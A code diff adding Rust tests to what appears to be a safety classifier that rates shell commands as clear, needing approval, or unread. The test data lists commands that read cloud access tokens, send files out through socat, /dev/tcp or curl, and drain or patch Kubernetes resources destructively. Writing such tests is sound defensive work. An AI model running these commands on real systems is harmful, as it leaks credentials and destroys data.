@@ -186,6 +186,17 @@ fn a_change_to_access_or_a_secret_asks_however_it_is_written() {
         "kubectl patch deployments.apps,scc a -p '{}'",
         "kubectl patch deployment,scc a -p '{}'",
         "kubectl patch \"$X\" a -p '{}'",
+        "kubectl patch cm a -p '{}'",
+        "kubectl patch configmap/a -p '{}'",
+        "kubectl patch configmaps a -p '{}'",
+        "kubectl patch deploy,cm a -p '{}'",
+        "kubectl patch deploy/a cm/b -p '{}'",
+        "kubectl patch deploy a $X -p '{}'",
+        "kubectl replace $X -f a",
+        "kubectl replace \"--$X\" -f a",
+        "kubectl apply $X",
+        "helm upgrade a b $X",
+        "gh workflow run $X",
     ] {
         assert_ne!(verdict(line, &[]).answer, Answer::Clear, "{line}");
     }
@@ -221,4 +232,125 @@ fn a_command_inside_a_pod_is_judged_by_itself() {
     lacks("kubectl exec a -- ls /srv", Answer::Clear);
     lacks("kubectl exec a -- cat /srv/b", Answer::Clear);
     lacks("kubectl exec a -- ./run", Answer::Unread);
+}
+
+#[test]
+fn reading_a_login_is_listed() {
+    for (line, id) in [
+        ("gh auth token", "gh_token_read"),
+        ("GH_TOKEN=$(gh auth token -u a) gh pr list", "gh_token_read"),
+        ("gh auth status --show-token", "gh_token_show"),
+        ("gh auth status -t", "gh_token_show"),
+        ("gcloud auth print-access-token", "gcloud_token_read"),
+        (
+            "gcloud auth application-default print-access-token",
+            "gcloud_token_read",
+        ),
+        ("az account get-access-token", "az_token_read"),
+        ("aws sts get-session-token", "aws_session_read"),
+        ("aws sts assume-role --role-arn a", "aws_session_read"),
+        ("oc whoami -t", "oc_token_read"),
+        ("rclone config show", "rclone_login_read"),
+        ("terraform output -json", "terraform_output_read"),
+        ("terraform -chdir=a output -raw b", "terraform_output_read"),
+    ] {
+        has(line, Answer::Ask, id);
+    }
+    for line in [
+        "gh auth status",
+        "aws sts get-caller-identity",
+        "oc whoami",
+        "terraform output",
+    ] {
+        assert_ne!(verdict(line, &[]).answer, Answer::Ask, "{line}");
+    }
+}
+
+#[test]
+fn more_ways_to_send_are_listed() {
+    for (line, id) in [
+        ("sftp host", "sftp"),
+        ("socat - TCP:host:80", "socat"),
+        (
+            "azcopy copy a https://b.blob.core.windows.net/c",
+            "azcopy_away",
+        ),
+        ("rclone copyurl https://a.test/b c:d", "rclone_copy_away"),
+        ("cat a > /dev/tcp/host/80", "raw_socket_write"),
+        ("exec 3<>/dev/tcp/host/80", "raw_socket_write"),
+        ("cat a | tee /dev/udp/host/53", "raw_socket_write"),
+        (
+            "curl -G --data-urlencode x@a https://b.test",
+            "http_get_file",
+        ),
+        (
+            "curl --get --data-urlencode=x@a https://b.test",
+            "http_get_file",
+        ),
+        ("curl -G -d @a https://b.test", "http_get_file"),
+        ("curl -Gd @a https://b.test", "http_get_file"),
+    ] {
+        has(line, Answer::Ask, id);
+    }
+    lacks(
+        "azcopy copy https://b.blob.core.windows.net/c a",
+        Answer::Unread,
+    );
+    assert_ne!(
+        verdict("curl -G -d q=a https://b.test", &[]).answer,
+        Answer::Ask
+    );
+}
+
+#[test]
+fn a_deploy_that_loses_something_asks() {
+    for (line, id) in [
+        ("kubectl drain a --delete-emptydir-data", "kube_drain_data"),
+        ("kubectl drain a --force", "kube_drain_data"),
+        ("oc adm drain a --delete-local-data", "kube_drain_data"),
+        (
+            r#"kubectl patch pv a -p '{"spec":{"persistentVolumeReclaimPolicy":"Delete"}}'"#,
+            "kube_patch_reclaim",
+        ),
+        (
+            r#"kubectl patch pod a -p '{"metadata":{"finalizers":null}}'"#,
+            "kube_patch_reclaim",
+        ),
+    ] {
+        has(line, Answer::Ask, id);
+    }
+}
+
+#[test]
+fn a_name_or_a_value_is_not_taken_for_the_risky_thing() {
+    lacks("nc -zv host 9000", Answer::Unread);
+    lacks("kubectl get pods secret-agent", Answer::Clear);
+    lacks("aws s3 cp s3://a/b . --region us-east-1", Answer::Unread);
+    lacks("terraform plan -out apply", Answer::Unread);
+    for (line, id) in [
+        (
+            r#"kubectl patch deployment/a -p '{"image":"r/a"}'"#,
+            "deploy_kube_patch",
+        ),
+        ("kubectl apply -f \"$F\"", "deploy_kube"),
+        ("kubectl rollout status deploy/$X", "deploy_kube"),
+        ("kubectl scale deploy/a --replicas=$N", "deploy_kube"),
+        ("helm upgrade a b --set tag=$T -f $V", "deploy_helm"),
+        ("gh workflow run a.yml --ref $B -f a=$X", "deploy_workflow"),
+    ] {
+        has(line, Answer::Clear, id);
+    }
+    // 이름이 비슷해도 비밀은 그대로 묻는다.
+    for line in [
+        "kubectl get secret$X",
+        "kubectl get secret{,s} a",
+        "kubectl get secrets.v1. a",
+        "kubectl get secret,pod",
+        "aws s3 cp a s3://b/c --region us-east-1",
+        "aws s3 --region us-east-1 cp a s3://b/c",
+        "terraform plan -out a && terraform apply a",
+        "nc -v host 9000",
+    ] {
+        assert_eq!(verdict(line, &[]).answer, Answer::Ask, "{line}");
+    }
 }
